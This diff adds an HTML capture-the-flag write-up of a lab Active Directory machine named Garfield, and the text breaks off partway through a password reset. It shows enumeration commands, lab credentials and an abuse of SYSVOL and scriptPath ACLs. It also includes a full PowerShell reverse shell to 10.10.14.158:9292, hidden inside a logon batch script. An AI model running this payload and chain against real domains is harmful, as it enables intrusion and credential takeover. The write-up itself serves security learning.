@@ -1,0 +1,787 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="Garfield Machine Writeup - Hard Windows Active Directory box focused on ACL abuse and RODC misconfigurations" />
+  <meta name="keywords" content="Active Directory, ACL abuse, RODC, BloodHound, Kerberos, SMB, LDAP, scriptPath, Windows, Penetration Testing" />
+  <meta name="author" content="ANXS3C" />
+  <title>Garfield Machine Writeup - ANXS3C</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
+  <link rel="stylesheet" href="../../../css/style.css" />
+  <link rel="stylesheet" href="../../../css/writeup.css" />
+  <script src="../../../js/writeup-enhancements.js" defer></script>
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>" />
+</head>
+<body class="writeup-page">
+  <a href="#main" class="skip-link">Skip to content</a>
+
+  <div class="cursor-dot" id="cursorDot"></div>
+  <div class="cursor-ring" id="cursorRing"></div>
+
+  <div class="writeup-progress" role="progressbar" aria-label="Reading progress">
+    <div class="progress-bar" id="writeupProgress"></div>
+  </div>
+
+  <nav class="navbar" id="navbar">
+    <div class="container">
+      <a href="../../../" class="logo"><span>🛡️ </span>ANXS<span>3C</span></a>
+      <ul class="nav-links" id="navLinks">
+        <li><a href="https://anxs3c.github.io/#writeups">Writeups</a></li>
+      </ul>
+      <div class="nav-controls">
+        <button class="theme-toggle" id="themeToggle" aria-label="Toggle theme">
+          <i class="fas fa-moon"></i>
+        </button>
+        <button class="hamburger" id="hamburger" aria-label="Toggle menu">
+          <span></span><span></span><span></span>
+        </button>
+      </div>
+    </div>
+  </nav>
+
+  <div class="cyber-lines" aria-hidden="true">
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+    <div class="line-vertical"></div>
+  </div>
+
+  <main id="main">
+    <div class="writeup-container">
+      <header class="writeup-header">
+        <div class="badge">Writeup</div>
+        <h1>Garfield <span class="highlight">Machine</span></h1>
+        <p class="subtitle">
+          Hard Windows Active Directory machine focused on ACL abuse and RODC misconfigurations -
+          from a low-privileged user to full domain compromise
+        </p>
+        <div class="writeup-meta">
+          <span class="meta-tag"><i class="fas fa-tag"></i> Active Directory</span>
+          <span class="meta-tag"><i class="fas fa-signal"></i> Hard</span>
+          <span class="meta-tag"><i class="fas fa-calendar"></i> November 2026</span>
+          <span class="meta-tag"><i class="fas fa-server"></i> Windows Server</span>
+          <span class="meta-tag"><i class="fas fa-user"></i> ANXS3C</span>
+          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c/Garfield_Machine_Writeup" target="_blank" rel="noopener">GitHub</a></span>
+        </div>
+      </header>
+
+      <nav class="toc" aria-label="Table of Contents">
+        <div class="toc-header">
+          <i class="fas fa-list" aria-hidden="true"></i>
+          <h3>Contents</h3>
+        </div>
+        <ul class="toc-grid">
+          <li><a href="#machine-info">Machine Info</a></li>
+          <li><a href="#about">About</a></li>
+          <li><a href="#recon">Reconnaissance</a></li>
+          <li><a href="#smb">SMB Enumeration</a></li>
+          <li><a href="#ldap">LDAP Enumeration</a></li>
+          <li><a href="#bloodhound">BloodHound Enumeration</a></li>
+          <li><a href="#writable-ad">Enumerating Writable AD Objects</a></li>
+          <li><a href="#results">Enumeration Results</a></li>
+          <li><a href="#logon-script">Exploiting Logon Script Abuse</a></li>
+          <li><a href="#privesc">Privilege Escalation</a></li>
+        </ul>
+      </nav>
+
+      <article class="writeup-body">
+
+        <!-- ======================== MACHINE INFO ======================== -->
+        <h2 id="machine-info">Machine info</h2>
+
+        <div class="table-wrapper">
+          <table>
+            <caption>Target summary</caption>
+            <thead>
+              <tr><th>Field</th><th>Value</th></tr>
+            </thead>
+            <tbody>
+              <tr><td><strong>Target / Hostname</strong></td><td><code>DC01.garfield.htb</code> (<code>10.129.244.207</code>)</td></tr>
+              <tr><td><strong>Operating System</strong></td><td>Windows Server (Active Directory)</td></tr>
+              <tr><td><strong>Difficulty</strong></td><td><code>Hard</code></td></tr>
+              <tr><td><strong>Operator / Author</strong></td><td><strong>ANXS3C</strong></td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="warning-box">
+          <strong>Disclaimer &amp; Terms of Use</strong><br />
+          This writeup is published strictly for <strong>educational purposes, authorized security research, and defensive awareness</strong>. All techniques, commands, and exploitation steps documented herein were performed exclusively within a controlled, authorized virtual lab environment.<br /><br />
+          <strong>Do not</strong> attempt to apply these methods against any system, network, or infrastructure without explicit, prior written authorization from the system owner. Unauthorized access to computer systems is illegal. The author (<strong>ANXS3C</strong>) assumes no responsibility or liability for any misuse, damage, or legal consequences resulting from the information provided in this repository.
+        </div>
+
+        <figure>
+          <img src="./imgs/GARFIELD.png" alt="Garfield machine banner" />
+          <figcaption>Garfield</figcaption>
+        </figure>
+
+        <p>
+          As is common in real life pentests, you will start the Garfield box with credentials for the following account
+          <code>j.arbuckle</code> / <code>Th1sD4mnC4t!@1978</code>
+        </p>
+
+        <!-- ======================== ABOUT ======================== -->
+        <h2 id="about">About</h2>
+        <p>
+          Garfield is a hard-difficulty Windows Active Directory machine that focuses on <code>ACL abuse</code> and
+          <code>RODC misconfigurations</code>. Starting from a low-privileged domain user, we identify
+          <strong>writable attributes</strong> through manual <strong>ACL enumeration</strong> and exploit the
+          <code>scriptPath property</code> to gain <strong>code execution</strong>.
+        </p>
+        <p>
+          <strong>The attack chain</strong> progresses through <strong>password reset abuse</strong>, followed by
+          <strong>RODC attribute manipulation</strong>, ultimately leading to extraction of privileged credentials and
+          <strong>full domain compromise</strong>.
+        </p>
+
+        <!-- ======================== RECONNAISSANCE ======================== -->
+        <h2 id="recon">Reconnaissance</h2>
+
+        <p><strong>Discover open ports</strong></p>
+        <p>I started by performing a full TCP port scan against the target</p>
+
+        <pre data-lang="bash"><code>nmap -Pn -vv --min-rate 5000 -p- --open $target -oN open-ports</code></pre>
+
+        <pre data-lang="text"><code>.
+..
+Discovered open port 135/tcp on 10.129.244.207
+Discovered open port 3389/tcp on 10.129.244.207
+Discovered open port 139/tcp on 10.129.244.207
+Discovered open port 53/tcp on 10.129.244.207
+Discovered open port 464/tcp on 10.129.244.207
+Discovered open port 445/tcp on 10.129.244.207
+Discovered open port 3268/tcp on 10.129.244.207
+Discovered open port 389/tcp on 10.129.244.207
+Discovered open port 593/tcp on 10.129.244.207
+Discovered open port 636/tcp on 10.129.244.207
+Discovered open port 88/tcp on 10.129.244.207
+..
+.</code></pre>
+
+        <p>I extracted their port numbers and stored them in a comma-separated variable</p>
+
+        <pre data-lang="bash"><code>ports=$(cat open-ports | tail -n +2 | awk -F '/' '{print $1}' | tr '\n' ',' | sed 's/,,$//')</code></pre>
+
+        <figure>
+          <img src="./imgs/extracted-ports-enum.png" alt="Extracted open ports" />
+          <figcaption>Extracted port list</figcaption>
+        </figure>
+
+        <p><strong>identify services, versions and informations</strong></p>
+        <p>I performed a targeted scan to enumerate the exposed services, determine their versions, and retrieve information</p>
+
+        <pre data-lang="bash"><code>nmap -Pn -vv -sC -sV --min-rate 5000 --max-retries 3 -p $ports $target -oN serv-vers-infos.txt</code></pre>
+
+        <pre data-lang="text"><code>Target_Name: GARFIELD
+NetBIOS_Domain_Name: GARFIELD
+NetBIOS_Computer_Name: DC01
+DNS_Domain_Name: garfield.htb
+DNS_Computer_Name: DC01.garfield.htb
+DNS_Tree_Name: garfield.htb
+Product_Version: 10.0.17763
+System_Time: 2026-11-01T08:45:28+00:00
+Service Info: Host: DC01; OS: Windows;
+Microsoft Windows Kerberos (server time: 2026-11-25 20:34:30Z)</code></pre>
+
+        <h3>Configuring Domain Name Resolution</h3>
+        <p>
+          After identifying the target as an Active Directory Domain Controller, I added its <strong>hostname</strong>
+          and fully qualified domain name (<strong>FQDN</strong>) to my local <strong>/etc/hosts</strong> file, This
+          allowed me to resolve the domain and DC hostname locally without relying on external DNS resolution
+        </p>
+
+        <pre data-lang="bash"><code>sudo echo "$target garfield.htb DC01.garfield.htb" | sudo tee -a /etc/hosts</code></pre>
+
+        <h3>Identifying and Correcting Kerberos Clock Skew</h3>
+        <p>
+          Before proceeding with Kerberos enumeration, I checked the time synchronization <strong>between</strong> my
+          attacking machine and the Domain Controller
+        </p>
+        <p>
+          <code>Kerberos</code> relies on <code>time synchronization</code> between the <code>client</code> and the
+          <code>Domain Controller</code> to validate <code>authentication timestamps</code> and prevent
+          <code>replay attacks</code>, by default, active directory allows a maximum clock difference of 5 minutes.
+          If this threshold is exceeded, <code>Kerberos authentication</code> may fail even when valid credentials
+          are provided, resulting in errors such as <code>KRB_AP_ERR_SKEW</code>
+        </p>
+        <p>During service enumeration, I identified the Domain Controller's system time:</p>
+
+        <pre data-lang="bash"><code>timedatectl
+ntpdate -q $target</code></pre>
+
+        <p>
+          my local machine reported : 03:12:47 <br />
+          targeted machine reported : 08:45:28
+        </p>
+        <p>
+          <strong>calculating the clock skew</strong> :<br />
+          <code>clock skew</code> = (08:45:28 - 03:12:47) = 05:32:41
+        </p>
+
+        <div class="highlight-box">
+          Domain Controller: <code>08:45:28</code><br />
+          Attacking Machine: <code>03:12:47</code><br />
+          Clock Skew: <code>05:32:41</code>
+        </div>
+
+        <p>
+          This indicated a clock difference of 5 hours, 32 minutes, and 41 seconds, significantly exceeding the
+          default <strong>Kerberos tolerance</strong> of 5 minutes. Therefore, I needed to synchronize my attacking
+          machine's clock with the Domain Controller before performing Kerberos-based enumeration and authentication
+        </p>
+        <p>I disabled the local <code>NTP</code> synchronization service:</p>
+
+        <pre data-lang="bash"><code>sudo timedatectl set-ntp false</code></pre>
+
+        <p>
+          I then synchronized my local system clock with the <strong>NTP server</strong> running on the target
+          <strong>Domain Controller</strong> to prevent <strong>Kerberos clock skew</strong> issues:
+        </p>
+
+        <pre data-lang="bash"><code>sudo ntpdate -u $target</code></pre>
+
+        <!-- ======================== SMB ENUMERATION ======================== -->
+        <h2 id="smb">SMB Enumeration</h2>
+
+        <h3>Checking SMB Connectivity and Authentication</h3>
+        <p>
+          After synchronizing my system clock with the Domain Controller, I moved to SMB enumeration to identify
+          <strong>accessible shares</strong>, validate the discovered <strong>credentials</strong>, and inspect
+          potential <strong>access</strong> control weaknesses.
+        </p>
+        <p>I first checked whether the SMB service was reachable on TCP port 445:</p>
+
+        <pre data-lang="bash"><code>nc -vz $target 445</code></pre>
+
+        <p>I verified the provided credentials</p>
+
+        <pre data-lang="bash"><code>nxc smb $target -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978'</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum1.png" alt="SMB authentication validation" />
+          <figcaption>SMB credential validation</figcaption>
+        </figure>
+
+        <h3>Enumerating SMB Shares</h3>
+        <p>After validating the credentials, I enumerated the available SMB shares using smbclient:</p>
+
+        <pre data-lang="bash"><code>smbclient -L //$target/ -U 'j.arbuckle'</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum2.png" alt="SMB share listing with smbclient" />
+          <figcaption>SMB shares</figcaption>
+        </figure>
+
+        <p>
+          I also used smbmap to inspect share permissions and identify which resources were accessible to the
+          authenticated user
+        </p>
+
+        <pre data-lang="bash"><code>smbmap -H $target -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978'</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum3-1.png" alt="smbmap share permissions" />
+          <figcaption>Share permissions via <code>smbmap</code></figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/smb-enum3-2.png" alt="smbmap share permissions" />
+          <figcaption>Share permissions via <code>smbmap</code> </figcaption>
+        </figure>
+
+        <p>
+          Since <code>SYSVOL</code> is a standard Active Directory share used to distribute domain-related policies
+          and <code>scripts</code>, I investigated its <strong>contents</strong> and <strong>permissions</strong>.
+        </p>
+
+        <h3>Investigating Directory and File ACLs / SYSVOL Share Permissions</h3>
+        <p>
+          I used <strong>smbcacls</strong> to enumerate the Access Control Lists (ACLs) associated with the
+          domain's scripts directory.
+        </p>
+
+        <pre data-lang="bash"><code>smbcacls //$target/SYSVOL 'garfield.htb/scripts' -U 'j.arbuckle'</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum-acls1.png" alt="SYSVOL scripts ACLs" />
+          <figcaption>SYSVOL <code>scripts</code> ACLs</figcaption>
+        </figure>
+
+        <pre data-lang="text"><code>ACL:GARFIELD\IT Support:ALLOWED/OI|CI/RWXD</code></pre>
+
+        <p>
+          OI (Object Inherit): permissions can be inherited by files<br />
+          CI (Container Inherit): permissions can be inherited by subdirectories<br />
+          RWXD: represents read, write, execute, and delete permissions<br />
+        </p>
+        <p>
+          This entry indicated that the <code>IT Support group</code> had an <strong>allowed access control entry
+          on the scripts directory</strong>
+        </p>
+        <p>
+          This finding was particularly interesting because <code>write permissions on SYSVOL scripts</code> could
+          potentially provide <strong>an opportunity to modify domain-distributed scripts</strong>, depending on
+          the effective permissions and how those scripts are executed
+        </p>
+        <p>
+          I therefore continued investigating the script's contents and the effective permissions on the individual
+          file to determine whether this access could be leveraged as an attack vector
+        </p>
+
+        <p>I verified the membership group via ldap</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://garfield.htb -D 'j.arbuckle@garfield.htb' -W -b 'DC=garfield,DC=htb' '(sAMAccountName=j.arbuckle)' sAMAccountName MemberOf</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-enum2-1.png" alt="LDAP membership of j.arbuckle" />
+          <figcaption><code>j.arbuckle</code> -> <code>CN=IT Support,CN=Users,DC=garfield,DC=htb</code></figcaption>
+        </figure>
+
+        <pre data-lang="text"><code>j.arbuckle &gt; memberOf: CN=IT Support,CN=Users,DC=garfield,DC=htb</code></pre>
+
+        <p>
+          (as a result of ldap enumeration, the current user <code>j.arbuckle</code>
+          <strong>is a member of IT support' group</strong>)
+        </p>
+
+        <p>I then connected directly to the SYSVOL share to inspect its contents:</p>
+
+        <pre data-lang="bash"><code>smbclient //$target/SYSVOL -U 'j.arbuckle'</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum4.png" alt="SYSVOL share listing" />
+          <figcaption>SYSVOL contents</figcaption>
+        </figure>
+
+        <p>After locating <code>printerDetect.bat</code>, I downloaded it for offline inspection:</p>
+
+        <pre data-lang="bash"><code>get scripts\printerDetect.bat /tmp/printerDetect.bat</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum4-1.png" alt="Downloading printerDetect.bat" />
+          <figcaption>Downloading <code>printerDetect.bat</code></figcaption>
+        </figure>
+
+        <p>I identified the downloaded file type and reviewed its contents:</p>
+
+        <pre data-lang="bash"><code>file printerDetect.bat
+cat -n printerDetect.bat</code></pre>
+
+        <figure>
+          <img src="./imgs/smb-enum-file1.png" alt="File type check" />
+          <figcaption>File type</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/smb-enum-file1-1.png" alt="Contents of printerDetect.bat" />
+          <figcaption>Contents of <code>printerDetect.bat</code></figcaption>
+        </figure>
+
+        <!-- ======================== LDAP ENUMERATION ======================== -->
+        <h2 id="ldap">LDAP Enumeration</h2>
+
+        <h3>Identifying LDAP Exposure and Authentication</h3>
+        <p>I checked whether the ldap service was accessible on port 389:</p>
+
+        <pre data-lang="bash"><code>nc -vz $target 389</code></pre>
+
+        <p>I then verified the authentication access using the provided credentials:</p>
+
+        <pre data-lang="bash"><code>nxc ldap $target -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978'</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-auth-nxc.png" alt="LDAP authentication check" />
+          <figcaption>LDAP authentication</figcaption>
+        </figure>
+
+        <h3>Discovering the Domain Naming Context</h3>
+        <p>
+          Before querying individual objects, I identified the ldap naming contexts to determine the directory's
+          Base DN
+        </p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -b "" -s base "namingContexts"</code></pre>
+
+        <h3>Enumerating Domain Users</h3>
+        <p>I queried Active Directory for objects matching the person category and user object class</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b "DC=garfield,DC=htb" "(&amp;(ObjectCategory=person)(ObjectClass=user))"</code></pre>
+
+        <p>To extract only the usernames, I requested the sAMAccountName attribute:</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b "DC=garfield,DC=htb" "(&amp;(ObjectCategory=person)(ObjectClass=user))" sAMAccountName | grep -i samaccountname</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-enum-users.png" alt="LDAP user enumeration" />
+          <figcaption>Enumerated domain users</figcaption>
+        </figure>
+
+        <p>I saved the discovered usernames into a file for subsequent enumeration:</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b "DC=garfield,DC=htb" "(&amp;(ObjectCategory=person)(ObjectClass=user))" sAMAccountName | grep -i samaccountname | tail -n +1 | awk -F ':' '{print $2}' &gt; users.txt</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-enum-users-2.png" alt="LDAP user extraction" />
+          <figcaption>User list extraction</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/ldap-enum-extracted-users.png" alt="Extracted users.txt" />
+          <figcaption>Extracted <code>users.txt</code></figcaption>
+        </figure>
+
+        <p>I also queried the individual account to inspect its directory attributes:</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b "DC=garfield,DC=htb" "(&amp;(ObjectCategory=person)(ObjectClass=user)(samaccountname=j.arbuckle))"</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-enum-user1-attributes.png" alt="j.arbuckle LDAP attributes" />
+          <figcaption><code>j.arbuckle</code> attributes</figcaption>
+        </figure>
+
+        <h3>Enumerating Group Memberships</h3>
+        <p>During SMB enumeration, I identified that j.arbuckle belonged to the IT Support group.</p>
+        <p>I verified this relationship directly through LDAP:</p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b "DC=garfield,DC=htb" '(&amp;(objectCategory=person)(objectClass=user)(sAMAccountName=j.arbuckle))' memberOf</code></pre>
+
+        <p>The query returned:</p>
+        <pre data-lang="text"><code>memberOf: CN=IT Support,CN=Users,DC=garfield,DC=htb</code></pre>
+
+        <p>
+          This confirmed that j.arbuckle was a member of IT Support, establishing a relationship between the
+          authenticated account and the group previously identified in the SYSVOL ACL
+        </p>
+        <p>
+          I then retrieved the full attributes of the IT Support group to investigate its configuration and
+          membership:
+        </p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b 'DC=garfield,DC=htb' '(&amp;(objectClass=group)(cn=IT Support))' '*' '+'</code></pre>
+
+        <h3>Enumerating Domain Computers</h3>
+        <p>
+          I enumerated computer objects to identify domain-joined systems and understand the infrastructure
+          exposed through Active Directory
+        </p>
+
+        <pre data-lang="bash"><code>ldapsearch -x -LLL -H ldap://$target -D 'j.arbuckle@garfield.htb' -W -b 'DC=garfield,DC=htb' '(objectClass=computer)' sAMAccountName</code></pre>
+
+        <figure>
+          <img src="./imgs/ldap-enum-domain-controllers.png" alt="Domain computers" />
+          <figcaption>Domain computers</figcaption>
+        </figure>
+
+        <p>I continued my enumeration using bloodhound</p>
+
+        <!-- ======================== BLOODHOUND ======================== -->
+        <h2 id="bloodhound">Bloodhound Enumeration</h2>
+
+        <p>
+          After completing SMB, RPC, and LDAP enumeration, I moved to bloodhound to map the Active Directory
+          environment and identify relationships between users, groups, computers, and domain objects
+        </p>
+        <p>
+          My objective was to analyze the domain's attack paths, identify privilege relationships, and discover
+          potentially exploitable permissions that were not immediately obvious through traditional enumeration
+        </p>
+
+        <h3>Collecting Active Directory Data</h3>
+
+        <pre data-lang="bash"><code>bloodhound-python -ns 10.129.244.207 -d garfield.htb -dc DC01.garfield.htb -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' -c All</code></pre>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum1.png" alt="BloodHound data collection" />
+          <figcaption>BloodHound data collection</figcaption>
+        </figure>
+
+        <p>
+          After collection, I compressed the generated JSON files into an archive for importing into BloodHound:
+        </p>
+
+        <pre data-lang="bash"><code>zip -j bloodhound-json-res.zip bloodhound-json-res/*.json</code></pre>
+
+        <h3>BloodHound</h3>
+        <p>
+          I started the Neo4j database service, which BloodHound uses as its graph database backend, and launched
+          the bloodhound interface
+        </p>
+
+        <pre data-lang="bash"><code>sudo neo4j start
+bloodhound</code></pre>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum-domain-users.png" alt="BloodHound domain users" />
+          <figcaption>BloodHound - domain users</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum-l-wilson-priv-on-l-wilson-adm.png" alt="l.wilson privileges on l.wilson_adm" />
+          <figcaption><code>l.wilson</code> -> <code>l.wilson_adm</code> privileges</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum-l-wilson-adm-priv-on-rdodc01.png" alt="l.wilson_adm privileges on RODC01" />
+          <figcaption><code>l.wilson_adm</code> -> <code>RODC01</code> privileges</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum-l-wilson-adm-priv-on-rdodc01-1.png" alt="l.wilson_adm privileges on RODC01 " />
+          <figcaption><code>l.wilson_adm</code> -> <code>RODC01</code> privileges </figcaption>
+        </figure>
+
+        <!-- ======================== WRITABLE AD OBJECTS ======================== -->
+        <h2 id="writable-ad">Enumerating Writable Active Directory Objects</h2>
+
+        <p>
+          In addition to graph analysis, I used bloodyAD to identify Active Directory objects and attributes that
+          the authenticated user could potentially modify
+        </p>
+        <p>
+          I restricted the query to user objects using --otype USER and enabled detailed output to inspect the
+          writable attributes and associated permissions
+        </p>
+
+        <pre data-lang="bash"><code>bloodyAD -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' -d garfield.htb --host $target get writable --otype USER --detail</code></pre>
+
+        <figure>
+          <img src="./imgs/bloodyad-enum-writeable1.png" alt="Writable AD objects" />
+          <figcaption>Writable AD user objects</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/bloodyad-enum-writeable1-1.png" alt="Writable AD objects " />
+          <figcaption>Writable AD user objects </figcaption>
+        </figure>
+
+        <figure>
+          <img src="./imgs/bloodyad-enum-writeable1-3.png" alt="Writable AD objects " />
+          <figcaption>Writable AD user objects </figcaption>
+        </figure>
+
+        <!-- ======================== RESULTS ======================== -->
+        <h2 id="results">Enumeration Results</h2>
+
+        <p>
+          The results revealed that <code>j.arbuckle had write permissions on the scriptPath attribute</code> of
+          several user objects, including Guest, krbtgt_8245, Liz Wilson, and Liz Wilson ADM
+        </p>
+        <p>
+          This identified additional potential <code>ACL misconfigurations</code> that could be investigated for
+          <strong>privilege escalation</strong> or <strong>lateral movement</strong>
+        </p>
+        <p>During ACL enumeration, I identified two ACL abuse opportunities:</p>
+
+        <p>
+          <code>ACL abuse 1</code> (SMB Share / File System ACL) (smbcacls)
+        </p>
+        <p>
+          I discovered that the <strong>GARFIELD\IT Support group</strong> had <strong>RWXD permissions</strong> on
+          the <strong>scripts directory</strong> within the <strong>SYSVOL share</strong>. These permissions
+          provided read, write, execute, and delete access, making the directory worth investigating for potential
+          logon script abuse
+        </p>
+
+        <p>
+          <code>ACL abuse 2</code> (Active Directory Object ACL) (bloodyad)
+        </p>
+        <p>
+          I identified that <strong>j.arbuckle had WriteProperty permissions over the scriptPath attribute</strong>
+          of multiple user objects, including Liz Wilson ADM
+        </p>
+        <p>
+          since scriptPath is associated with user logon scripts, this represented a potential opportunity to
+          investigate <code>logon script abuse</code>, particularly against the Liz Wilson ADM account
+        </p>
+        <p>
+          These two misconfigurations presented a clear attack path: uploading a malicious payload to the writable
+          <code>SYSVOL\scripts</code> directory and modifying the <code>scriptPath</code> attribute of a privileged
+          user like Liz Wilson ADM to execute it upon logon
+        </p>
+
+        <!-- ======================== LOGON SCRIPT ABUSE ======================== -->
+        <h2 id="logon-script">Exploiting Logon Script Abuse (Privilege Escalation)</h2>
+
+        <p>
+          To chain the two identified ACL misconfigurations, I created a malicious batch logon script
+          (<code>printerDetect.bat</code>) containing a Base64-encoded PowerShell reverse shell and configured the
+          target user's <code>scriptPath</code> attribute to execute it upon logon
+        </p>
+
+        <h3>Weaponization</h3>
+        <p>
+          To exploit the writable <code>SYSVOL</code> share, I generated a PowerShell reverse shell payload and
+          encoded it in <strong>UTF-16LE Base64</strong> to prevent character escaping issues inside a batch script:
+        </p>
+
+        <pre data-lang="bash"><code>PSCMD='$client = New-Object System.Net.Sockets.TCPClient("10.10.14.158",9292);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&gt;&amp;1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "&gt; ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()'
+
+ENC_PSCMD=$(echo -n $PSCMD | iconv -t UTF-16LE | base64 -w 0)</code></pre>
+
+        <p>
+          Next, I embedded the encoded command inside <code>printerDetect.bat</code> so it executes silently when
+          triggered:
+        </p>
+
+        <pre data-lang="bash"><code>cat &lt;&lt; EEE &gt; printerDetect.bat
+@echo off
+powershell -nop -noni -w hidden -ep bypass -enc $ENC_PSCMD
+EEE</code></pre>
+
+        <figure>
+          <img src="./imgs/weaponization.png" alt="Weaponized printerDetect.bat" />
+          <figcaption>Weaponized <code>printerDetect.bat</code></figcaption>
+        </figure>
+
+        <h3>Delivery</h3>
+        <p>I connected to the <code>SYSVOL</code> share, removed the original and put new script</p>
+
+        <pre data-lang="bash"><code>smbclient //garfield.htb/SYSVOL -U 'j.arbuckle%Th1sD4mnC4t!@1978' -c 'recurse ON; prompt OFF; cd garfield.htb/scripts; del printerDetect.bat'
+
+smbclient //garfield.htb/SYSVOL -U 'j.arbuckle%Th1sD4mnC4t!@1978' -c 'recurse ON; prompt OFF; cd garfield.htb/scripts; put printerDetect.bat'</code></pre>
+
+        <figure>
+          <img src="./imgs/del-old-put-new.png" alt="Replacing printerDetect.bat on SYSVOL" />
+          <figcaption>Replacing <code>printerDetect.bat</code></figcaption>
+        </figure>
+
+        <h3>Hijacking the Target User's scriptPath Attribute</h3>
+
+        <!--
+        before set scripthPath for l.wilson:
+
+        <img src='./imgs/before-set-scriptPath-object-on-lizwilson.png'>
+
+        -->
+
+        <p>
+          I abused <code>j.arbuckle</code>'s <code>WriteProperty</code> permissions to update <code>scriptPath</code>
+          attribute of <strong>l.wilson</strong>, so that it pointed to the newly uploaded
+          <code>printerDetect.bat</code> file:
+        </p>
+
+        <pre data-lang="bash"><code>bloodyAD -d garfield.htb --host $target -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' set object 'CN=Liz Wilson,CN=Users,DC=garfield,DC=htb' scriptPath -v printerDetect.bat</code></pre>
+
+        <figure>
+          <img src="./imgs/set-scriptpath-to-target-user.png" alt="Setting scriptPath on l.wilson" />
+          <figcaption>Setting <code>scriptPath</code> via bloodyAD</figcaption>
+        </figure>
+
+        <p>scriptPath for l.wilson was added :</p>
+
+        <figure>
+          <img src="./imgs/after-set-scriptPath-object-on-lizwilson.png.png" alt="scriptPath applied to l.wilson" />
+          <figcaption><code>scriptPath</code> applied to <code>l.wilson</code></figcaption>
+        </figure>
+
+        <h3>Lateral Movement to (l.wilson)</h3>
+        <p>
+          After setting up listener on port 9292 and waiting for the target user's logon event to trigger the
+          script
+        </p>
+        <p>
+          As result I received a reverse shell connection as <code>GARFIELD\l.wilson</code>, successfully
+          achieving lateral movement:
+        </p>
+
+        <figure>
+          <img src="./imgs/lateralmovement1.png" alt="Reverse shell as GARFIELD\l.wilson" />
+          <figcaption>Shell as <code>GARFIELD\l.wilson</code></figcaption>
+        </figure>
+
+        <!-- ======================== PRIVILEGE ESCALATION ======================== -->
+        <h2 id="privesc">Privilege Escalation (l.wilson to l.wilson_adm)</h2>
+
+        <h3>BloodHound Analysis</h3>
+        <p>
+          After compromising l.wilson, I reviewed her outbound object control permissions and discovered that
+          <code>l.wilson</code> has the <strong><code>ForceChangePassword</code></strong> privilege over the
+          administrative account <code>l.wilson_adm</code>.
+        </p>
+
+        <figure>
+          <img src="./imgs/bloodhound-enum-l-wilson-priv-on-l-wilson-adm.png" alt="l.wilson ForceChangePassword on l.wilson_adm" />
+          <figcaption><code>ForceChangePassword</code> on <code>l.wilson_adm</code></figcaption>
+        </figure>
+
+        <p>
+          This privilege allows me as l.wilson to reset the password of target user without knowing their
+          current password
+        </p>
+
+        <h3>Resetting l.wilson_adm's Password</h3>
+        <p>From l.wilson session, I reset password of l.wilson_adm:</p>
+
+        <pre data-lang="powershell"><code>$npassw = ConvertTo-SecureString 'RedTeam@2026' -AsPlainText -Force
